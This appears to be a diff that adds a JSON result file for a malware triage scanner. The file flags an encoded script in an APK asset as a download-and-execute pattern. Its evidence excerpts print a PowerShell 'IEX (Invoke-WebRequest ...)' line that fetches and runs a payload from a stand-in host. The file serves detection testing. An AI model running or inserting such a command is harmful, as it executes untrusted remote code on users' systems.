@@ -1,0 +1,34 @@
+{
+  "passed": true,
+  "sample_id": "8e356ad4-54d9-497c-8932-43123c5acff0",
+  "analysis_id": "2fe317ed-b36e-49b4-bae8-96aff45c80d0",
+  "malware_triage_score": 40,
+  "security_review_priority": 0,
+  "independent_finding": {
+    "id": "script.download_execute",
+    "title": "Script combines network retrieval and code execution",
+    "points": 40,
+    "origin": "assets/control.txt / base64@0",
+    "transformations": [
+      "utf-8",
+      "base64 \u2192 utf-8 at character 0"
+    ],
+    "evidence": [
+      {
+        "match": "Invoke-WebRequest",
+        "character_offset": 5,
+        "excerpt": "IEX (Invoke-WebRequest 'https://asset-control.invalid/payload')"
+      },
+      {
+        "match": "IEX",
+        "character_offset": 0,
+        "excerpt": "IEX (Invoke-WebRequest 'https://asset-control.invalid/payload')"
+      }
+    ],
+    "interpretation": "Static suspicious pattern; intent and execution are unconfirmed."
+  },
+  "ai_status": "completed",
+  "report_id": "022c0bc5-137b-5c18-a578-c3e2d3436f0d",
+  "pdf_pages": 4,
+  "scope": "Inert encoded-script fixture inside a derived APK; no installation or execution."
+}
